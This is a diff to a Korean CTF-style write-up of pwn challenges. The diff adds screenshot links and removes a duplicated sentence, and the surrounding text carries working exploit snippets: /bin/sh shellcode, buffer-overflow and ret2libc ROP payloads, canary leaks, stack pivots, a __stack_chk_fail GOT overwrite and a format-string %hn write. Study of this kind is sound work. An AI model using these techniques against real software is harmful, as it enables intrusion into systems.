@@ -39,7 +39,7 @@ ASLR은 재현성을 위해 자식 프로세스에서 `personality(0x0040000)`�
 
 ## Chapter 01. 전역 비교값을 밀어 올리는 오버플로우
 
-첫 문제는 Full RELRO에 NX, PIE까지 걸려 있지만 카나리는 없습니다. 보호기법이 꽤 붙어 있어도 익스플로잇이랄 것조차 없이, 입력 길이 검사가 빠진 `scanf("%s")` 하나가 전부입니다. 익스플로잇이랄 것도 없이 입력 길이 검사가 빠진 `scanf("%s")` 하나가 전부입니다.
+첫 문제는 Full RELRO에 NX, PIE까지 걸려 있지만 카나리는 없습니다. 보호기법이 꽤 붙어 있어도 익스플로잇이랄 것조차 없이, 입력 길이 검사가 빠진 `scanf("%s")` 하나가 전부입니다.
 
 ```c
 char admin[10] = "deny", id_input[20], pw_input[20];
@@ -67,6 +67,8 @@ payload = b"admin" + b"A"*17 + b"confirm"   # 5 + 17 + 7, 공백 없음
 
 NX가 꺼져 있으니 스택에서 코드를 실행할 수 있습니다. ret2shellcode로 갑니다. `jmp esp` 가젯은 없어서, 리턴 주소를 스택의 NOP 구간으로 돌려 셸코드까지 흐르게 했습니다.
 
+![ch2 취약 코드와 오프셋](/assets/img/space-alone/ch2_src.png)
+
 ```python
 sc = (b"\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e"
       b"\x89\xe3\x50\x53\x89\xe1\x31\xd2\xb0\x0b\xcd\x80")  # execve("/bin/sh")
@@ -84,6 +86,8 @@ payload = b"\x90"*268 + ret.to_bytes(4,"little") + b"\x90"*0x600 + sc
 
 `password`가 `ebp-0x18`이라 저장된 EIP까지 28바이트, 그 자리에 `shell`의 주소를 얹으면 끝입니다.
 
+![ch3 취약 코드와 오프셋](/assets/img/space-alone/ch3_src.png)
+
 ```python
 shell = 0x80491a6
 payload = b"A"*28 + p32(shell)   # 메뉴 5 선택 뒤 비밀번호로 전송
@@ -99,6 +103,8 @@ payload = b"A"*28 + p32(shell)   # 메뉴 5 선택 뒤 비밀번호로 전송
 
 문제는 libc 주소인데, 이 바이너리는 냉동창고 주소라며 `read`의 GOT 값을 printf로 찍어 줍니다. 그 값에서 `read`의 libc 내 오프셋을 빼면 libc 베이스가 나오고, 거기에 `system` 오프셋을 더하면 됩니다. "/bin/sh" 문자열은 바이너리 안 `MasterKey`에 박혀 있어 libc를 뒤질 필요도 없었습니다.
 
+![ch4 취약 코드와 오프셋](/assets/img/space-alone/ch4_src.png)
+
 ```python
 leak = int(line.split("0x")[1], 16)       # printf가 흘린 &read
 libc = leak - 0x1147d0                     # read 오프셋 제거
@@ -108,6 +114,8 @@ rop += p64(0x401216) + p64(system)               # ret 정렬 / system
 ```
 
 glibc 2.34부터 `__libc_csu_init`이 사라져 바이너리 안에서 `pop rdi; ret`을 찾기 번거로웠는데, 여기선 적당한 가젯이 남아 있었습니다. 이 챕터는 GOT 유출이 공짜로 주어져서 ASLR이 켜져 있어도 그대로 통합니다.
+
+![ch4 실행: &read 유출로 libc 역산](/assets/img/space-alone/ch4_run.png)
 
 ![Chapter 04 printf 유출 + ROP](/assets/img/space-alone/ch04.png)
 
@@ -121,6 +129,8 @@ No RELRO, NX, 카나리가 처음 등장합니다. 인증 함수에서 `username
 
 공간이 모자란 건 피벗으로 풀었습니다. `passwd` 버퍼 앞쪽에 진짜 ROP 체인을 미리 깔아 두고, 리턴 주소에는 libc의 `leave; ret`을, 저장된 rbp에는 버퍼 주소에서 8을 뺀 값을 넣습니다. 함수가 리턴하면서 `leave; ret`이 rsp를 버퍼 위로 꺾어 미리 깔아 둔 체인으로 떨어집니다.
 
+![ch5 취약 코드와 오프셋](/assets/img/space-alone/ch5_src.png)
+
 ```python
 pass_addr = main_rbp - 0xd0                 # 유출한 rbp에서 역산
 rop = p64(libc+0x2a3e5)+p64(libc+0x1d8678)+p64(libc+0x50d70)  # pop rdi; /bin/sh; system
@@ -130,6 +140,8 @@ pay = rop + b"B"*(56-len(rop)) + p64(canary) + p64(pass_addr-8) + p64(libc+0x4da
 
 피벗 뒤 system 진입 시점의 rsp 정렬이 16바이트에 맞아떨어져서, 모자랐던 정렬용 `ret` 없이도 셸이 떴습니다. 세 번 틀리면 30초 카운트다운이 돌고 나서야 함수가 리턴하는데, 그 리턴 지점에서 피벗이 걸립니다. 처음엔 이 카운트다운 출력이 1초마다 들어와서 읽기 함수의 타임아웃이 계속 연장되는 바람에 스크립트가 멈춰 버렸습니다. 대기 시간을 하드 캡으로 바꾸고 나서야 셸을 확인했습니다. one_gadget으로 1칸에 끝내려는 시도도 했는데 레지스터 제약이 안 맞아 매번 실패했고, 결국 피벗이 깔끔했습니다.
 
+![ch5 실행: 카나리와 rbp 유출](/assets/img/space-alone/ch5_run.png)
+
 ![Chapter 05 카나리 유출 + 스택 피벗](/assets/img/space-alone/ch05.png)
 
 ## Chapter 06. puts로 카나리를 흘리고 ret2libc
@@ -137,6 +149,8 @@ pay = rop + b"B"*(56-len(rop)) + p64(canary) + p64(pass_addr-8) + p64(libc+0x4da
 Partial RELRO, NX, 카나리입니다. 일기장 포인터 배열을 두고, 쓰기 메뉴가 `read(0, diary[i], 0x100)`으로 0x100바이트를 받습니다. rbp에 가장 가까운 버퍼(page5)가 `rbp-0xa0`이라, 여기를 넘기면 카나리와 리턴 주소에 닿습니다.
 
 카나리 유출은 ch5와 결이 같습니다. page5를 0x98바이트 채운 뒤 한 바이트 더 써서 카나리 최하위 널을 덮고, 읽기 메뉴의 `puts(diary[i])`로 카나리를 흘립니다. 값을 받은 뒤엔 최하위 널을 복원해 카나리를 그대로 맞춰 넣고 ret2libc로 리턴합니다.
+
+![ch6 취약 코드와 오프셋](/assets/img/space-alone/ch6_src.png)
 
 ```python
 os.write(fd, b"A"*0x98 + b"B")      # 카나리 LSB 덮고 puts로 흘림
@@ -147,6 +161,8 @@ pay += p64(libc+0x2a3e5)+p64(libc+0x1d8678)+p64(libc+0x2a3e6)+p64(libc+0x50d70)
 
 여기서는 익스플로잇보다 터미널에서 더 오래 붙잡혔습니다. pty 에코가 켜져 있어서 내가 보낸 입력이 출력에 섞여 되돌아왔고, 그 바람에 카나리라고 파싱한 게 사실은 내 입력 메아리였습니다. `tty.setraw(0)`으로 에코를 끄니 진짜 카나리가 깨끗하게 나왔습니다. diary 포인터 배열이 page5보다 한참 아래(`rbp-0x300`)에 있어서, 오버플로우로 포인터가 깨질 걱정은 없었습니다.
 
+![ch6 실행: 카나리 복원](/assets/img/space-alone/ch6_run.png)
+
 ![Chapter 06 카나리 유출 + ret2libc](/assets/img/space-alone/ch06.png)
 
 ## Chapter 07. 카나리 검사를 GOT로 흘려보내기
@@ -154,6 +170,8 @@ pay += p64(libc+0x2a3e5)+p64(libc+0x1d8678)+p64(libc+0x2a3e6)+p64(libc+0x50d70)
 Partial RELRO, NX, 카나리입니다. 제목이 알려 주듯 GOT 덮어쓰기가 핵심입니다. 메뉴 하나가 `scanf("%d", &idx)`로 받은 인덱스에 `scanf("%llu", &wire[idx])`로 값을 쓰는데, 인덱스 검증이 없어 전역 배열 기준 임의 쓰기가 됩니다. 값은 64비트 그대로라 어떤 주소든 넣을 수 있지만, 인덱스는 int라 배열에서 ±16GB 안쪽, 사실상 바이너리 자신의 GOT 정도만 닿습니다.
 
 다른 메뉴의 `read(0, wish, 0x200)`은 0x100 버퍼를 넘기는 오버플로우지만 카나리가 막습니다. 그래서 카나리 검사를 역이용했습니다. `__stack_chk_fail`의 GOT를 `leave; ret` 가젯 주소로 덮습니다. 그러면 카나리가 틀려 검사에 걸려도, 호출되는 건 abort가 아니라 `leave; ret`입니다. 이게 정상 에필로그와 똑같이 동작해서, 내가 덮어쓴 리턴 주소로 그냥 돌아갑니다. 카나리를 몰라도 우회가 됩니다.
+
+![ch7 취약 코드와 오프셋](/assets/img/space-alone/ch7_src.png)
 
 ```python
 # 1) wire[-12] = &__stack_chk_fail@got, 값으로 leave;ret(0x401405) 기록
@@ -164,6 +182,8 @@ payload = b"A"*0x108 + p64(junk_canary) + p64(junk_rbp) + rop
 
 one_gadget을 GOT에 얹어 보려고 후보를 한참 던졌지만 제약이 안 맞아 전부 실패했습니다. `__stack_chk_fail`을 `leave; ret`으로 바꾸는 쪽이 훨씬 결정적이고 깔끔했습니다. 이 트릭이 이번 세트에서 제일 마음에 들었습니다.
 
+![ch7 실행: GOT 덮기 후 셸](/assets/img/space-alone/ch7_run.png)
+
 ![Chapter 07 stack_chk_fail GOT 덮어쓰기](/assets/img/space-alone/ch07.png)
 
 ## Chapter 08. 포맷 스트링으로 분기 변수 한 글자 바꾸기
@@ -171,6 +191,8 @@ one_gadget을 GOT에 얹어 보려고 후보를 한참 던졌지만 제약이 �
 Partial RELRO, NX, 카나리이고 포맷 스트링 버그가 핵심입니다. 사용자 입력이 그대로 `fprintf`의 포맷 문자열로 들어갑니다. 바이너리 안에는 플래그를 읽어 주는 `open_emergency_medicine` 함수가 있고, 특정 분기 변수(`exitst_or_not`) 값이 맞으면 그쪽으로 빠집니다.
 
 이 변수는 `rbp-0x118`에 있고 현재 값이 `exist`를 뜻하는 `0x4012ea`입니다. 이걸 win 함수 주소 `0x401256`으로 바꾸면 됩니다. 두 값은 하위 2바이트만 다르니 `%hn` 한 번으로 충분합니다. 마침 포맷 스트링 첫 인자(rsi)가 `exitst_or_not + 8`을 가리켜서, 그 주소에서 8을 빼 쓸 대상을 잡았습니다.
+
+![ch8 취약 코드와 오프셋](/assets/img/space-alone/ch8_src.png)
 
 ```python
 # 1라운드: %p로 rsi 유출 -> exitst 주소 계산
@@ -181,6 +203,8 @@ payload = b"%4694c%10$hn" + b"    " + p64(exitst_addr)
 
 win 함수가 플래그를 20바이트만 읽어서 `FLAG{ch8_fsb_f0rmat_`까지만 화면에 떨어지지만, 분기를 틀어 win으로 진입한 것 자체가 목표였습니다.
 
+![ch8 실행: 포인터 유출과 FLAG](/assets/img/space-alone/ch8_run.png)
+
 ![Chapter 08 포맷 스트링으로 분기 변수 덮기](/assets/img/space-alone/ch08.png)
 
 ## Chapter 09. 가젯은 다 주는 ret2libc
@@ -189,12 +213,16 @@ Full RELRO, NX, 카나리 없음입니다. `read(0, buf, 0x70)`이 0x30 버퍼�
 
 Full RELRO라 GOT는 못 건드리지만 ret2libc엔 상관없습니다. 전역 `loop` 변수가 main 재진입을 막아 한 방 승부지만, 7칸이면 넉넉합니다.
 
+![ch9 취약 코드와 오프셋](/assets/img/space-alone/ch9_src.png)
+
 ```python
 pay = b"A"*56 + p64(0x4011e5) + p64(libc+0x1d8678) + p64(0x40101a) + p64(libc+0x50d70)
 #              pop rdi; ret      "/bin/sh"            ret 정렬        system
 ```
 
 이 챕터는 설계상 스택 피벗을 요구하는 쪽이었지만, ASLR을 꺼 둔 로컬에선 libc 주소가 고정이라 단순 ret2libc로 떨어집니다. 원래 의도대로라면 puts로 libc를 흘리고 재입력 가젯으로 2단계를 태워야 하는데, 그 경로는 리턴 공간과 `loop` 가드 때문에 훨씬 까다롭습니다. 로컬 클리어 기준으로는 ret2libc가 정직한 풀이라고 봤습니다.
+
+![ch9 실행: 고정 libc로 ret2libc](/assets/img/space-alone/ch9_run.png)
 
 ![Chapter 09 ret2libc](/assets/img/space-alone/ch09.png)
 
@@ -208,6 +236,8 @@ pay = b"A"*56 + p64(0x4011e5) + p64(libc+0x1d8678) + p64(0x40101a) + p64(libc+0x
 
 결국 추측을 버리고 정확히 읽었습니다. check_id의 `read(0, id_number, 0x20)`에서 프로세스가 블록된 동안 `/proc/<pid>/syscall`을 읽으면 read 시스템콜의 버퍼 인자가 그대로 나옵니다. 그게 `id_number`의 실제 주소라, 거기에 프레임 내 고정 오프셋을 더하면 password 주소가 바이트 단위로 떨어집니다.
 
+![ch10 취약 코드와 오프셋](/assets/img/space-alone/ch10_src.png)
+
 ```python
 buf = int(open("/proc/%d/syscall"%pid).read().split()[2], 16)  # read의 두 번째 인자
 pass_addr = buf + 0x40                     # id_number 기준 password 오프셋
@@ -215,6 +245,8 @@ pay = rop + b"B"*(72-len(rop)) + p64(canary) + p64(pass_addr-8) + p64(libc+0x4da
 ```
 
 이렇게 잡은 password 주소는 `0x7fffffffe2c0`으로, 처음 쓸어 봤던 범위 바깥이었습니다. 추측으로는 못 맞혔을 자리라, 정확히 읽는 게 답이라는 걸 다시 배웠습니다. count가 3이 되면 main이 리턴하고, 그 지점에서 피벗이 걸려 셸을 잡았습니다.
+
+![ch10 실행: 카나리·버퍼 주소 확보](/assets/img/space-alone/ch10_run.png)
 
 ![Chapter 10 FSB 유출 + 피벗으로 풀미티게이션 돌파](/assets/img/space-alone/ch10.png)
 
